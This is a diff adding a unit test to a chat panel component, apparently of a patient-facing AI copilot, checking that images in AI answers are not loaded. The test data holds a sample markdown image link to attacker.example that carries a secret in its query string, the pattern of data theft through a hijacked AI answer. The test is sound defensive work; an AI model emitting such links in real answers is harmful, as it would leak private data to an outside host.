@@ -52,6 +52,17 @@ describe("ChatPanel", () => {
     );
   });
 
+  it("does not load images from AI answers", async () => {
+    const text = "Summary ![chart](https://attacker.example/leak?d=secret) done";
+    respondWith([{ type: "message", messageId: "m1", text }, { type: "done" }]);
+    const { container } = render(<ChatPanel patient={patient} />);
+
+    await userEvent.click(screen.getByRole("button", { name: SUGGESTED_QUESTIONS[0] }));
+
+    expect(await screen.findByText(/Summary/)).toBeInTheDocument();
+    expect(container.querySelector("img")).toBeNull();
+  });
+
   it("sends typed questions with Enter and shows errors from the server", async () => {
     respondWith([{ type: "error", message: "Copilot is unavailable" }, { type: "done" }]);
     render(<ChatPanel patient={patient} />);
